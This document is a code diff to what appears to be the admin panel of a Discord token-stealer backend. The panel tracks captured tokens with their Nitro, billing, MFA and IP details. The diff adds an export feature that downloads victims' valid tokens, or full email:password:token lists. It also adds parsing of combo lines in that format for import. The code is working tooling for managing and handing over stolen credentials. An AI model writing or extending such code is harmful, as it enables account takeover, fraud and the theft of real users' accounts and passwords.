@@ -2407,7 +2407,8 @@ def admin_panel():
 <td style="color:#22c55e">{len(valid)}</td><td style="color:#ef4444">{len(invalid)}</td>
 <td style="color:#818cf8">{nitro}</td><td style="color:#eab308">{billing}</td>
 <td style="color:#94a3b8;font-family:monospace;font-size:12px">{_h.escape(last_ip)}</td>
-<td><button class="del-btn" onclick="delAccount('{_h.escape(acc["username"])}')">Delete</button></td></tr>'''
+<td><button class="exp-btn" onclick="exportTokens('{_h.escape(ident)}','{_h.escape(acc["username"])}')">Export</button>
+<button class="del-btn" onclick="delAccount('{_h.escape(acc["username"])}')">Delete</button></td></tr>'''
 
     # Login log rows
     log_rows = ''
@@ -2437,6 +2438,14 @@ tr:hover{background:rgba(99,102,241,0.05)}
 .add-btn:hover{background:#16a34a}
 .del-btn{padding:4px 12px;background:rgba(239,68,68,0.15);border:1px solid rgba(239,68,68,0.3);color:#ef4444;border-radius:6px;font-size:12px;cursor:pointer}
 .del-btn:hover{background:rgba(239,68,68,0.3)}
+.exp-btn{padding:4px 12px;background:rgba(34,197,94,0.15);border:1px solid rgba(34,197,94,0.3);color:#22c55e;border-radius:6px;font-size:12px;cursor:pointer;margin-right:6px}
+.exp-btn:hover{background:rgba(34,197,94,0.3)}
+.exp-overlay{position:fixed;top:0;left:0;right:0;bottom:0;background:rgba(0,0,0,0.7);display:none;align-items:center;justify-content:center;z-index:999}
+.exp-box{background:#12121e;border:1px solid #1e293b;border-radius:12px;padding:32px;text-align:center;max-width:400px;width:90%}
+.exp-box h3{margin-bottom:16px;color:#fff}
+.exp-box button{padding:10px 24px;border:none;border-radius:8px;font-size:13px;font-weight:600;cursor:pointer;margin:6px}
+.exp-box .btn-tok{background:#6366f1;color:#fff}.exp-box .btn-full{background:#22c55e;color:#fff}
+.exp-box .btn-cancel{background:#1e293b;color:#94a3b8}
 .msg{display:inline-block;margin-left:12px;color:#22c55e;font-size:13px;opacity:0;transition:opacity .3s}
 .msg.show{opacity:1}
 .stat-row{display:flex;gap:16px;margin-bottom:20px;flex-wrap:wrap}
@@ -2509,7 +2518,33 @@ function delAccount(u){
         else { alert(j.error||'Failed'); }
     });
 }
+var _expIdent='',_expUser='';
+function exportTokens(ident,user){
+    _expIdent=ident;_expUser=user;
+    document.getElementById('exp-overlay').style.display='flex';
+}
+function closeExport(){document.getElementById('exp-overlay').style.display='none'}
+function doExport(fmt){
+    closeExport();
+    fetch('/unknown_admin/api/export',{method:'POST',headers:{'Content-Type':'application/json'},
+        body:JSON.stringify({identifier:_expIdent,format:fmt})
+    }).then(function(r){return r.json()}).then(function(j){
+        if(j.download){
+            var blob=new Blob([j.download],{type:'text/plain'});
+            var a=document.createElement('a');
+            a.href=URL.createObjectURL(blob);
+            a.download='tokens_'+_expUser+'_'+_expIdent+'.txt';
+            a.click();
+        } else { alert(j.error||'No tokens'); }
+    });
+}
 </script>
+<div class="exp-overlay" id="exp-overlay" onclick="if(event.target===this)closeExport()">
+<div class="exp-box"><h3>Export Tokens</h3><p style="color:#94a3b8;font-size:14px;margin-bottom:16px">Choose export format</p>
+<button class="btn-tok" onclick="doExport('token')">Tokens Only</button>
+<button class="btn-full" onclick="doExport('full')">Email:Pass:Token</button><br>
+<button class="btn-cancel" onclick="closeExport()">Cancel</button>
+</div></div>
 </body></html>'''
     return make_response(page)
 
@@ -2542,6 +2577,29 @@ def admin_api_accounts():
             return jsonify({'error': 'Not found'}), 404
         _save_accounts(accs)
         return jsonify({'ok': True})
+
+@app.route('/unknown_admin/api/export', methods=['POST'])
+@_admin_required
+def admin_api_export():
+    data = request.get_json(force=True)
+    identifier = str(data.get('identifier', '')).strip()
+    fmt = data.get('format', 'token')
+    if not identifier:
+        return jsonify({'error': 'identifier required'}), 400
+    tkns = _load_tokens(identifier)
+    valid = tkns.get('valid', [])
+    if not valid:
+        return jsonify({'error': 'No valid tokens'})
+    lines = []
+    for t in valid:
+        tok = t.get('token', '')
+        if fmt == 'full':
+            email = t.get('email', '') or ''
+            pw = t.get('password', '') or ''
+            lines.append(f'{email}:{pw}:{tok}')
+        else:
+            lines.append(tok)
+    return jsonify({'ok': True, 'download': '\n'.join(lines)})
 
 @app.route('/unknown_admin/logout')
 def admin_logout():
@@ -2978,12 +3036,26 @@ def manager_action(identifier):
         existing.update(t.get('token') for t in tkns.get('invalid', []))
         new_entries = []
         dupes = 0
-        for tok in raw_tokens:
-            tok = str(tok).strip()
+        for raw in raw_tokens:
+            raw = str(raw).strip()
+            if not raw:
+                continue
+            # Support email:pass:token format
+            email_parsed = ''
+            pass_parsed = ''
+            tok = raw
+            parts = raw.split(':')
+            if len(parts) >= 3:
+                # Could be email:pass:token — token is usually the longest part
+                candidate = parts[-1]
+                if len(candidate) > 40:
+                    tok = candidate
+                    email_parsed = parts[0]
+                    pass_parsed = ':'.join(parts[1:-1])
             if tok and tok not in existing:
                 entry = {
                     'token': tok, 'user_id': '', 'username': '', 'display_name': '',
-                    'email': '', 'phone': '', 'password': '', 'ip': '', 'avatar_url': '',
+                    'email': email_parsed, 'phone': '', 'password': pass_parsed, 'ip': '', 'avatar_url': '',
                     'nitro': False, 'nitro_type': 0, 'mfa': False, 'has_billing': False,
                     'billing_type': '', 'guilds_count': 0, 'friend_count': 0, 'badges': 0,
                     'verified': False, 'captured_at': datetime.now(timezone.utc).isoformat(),
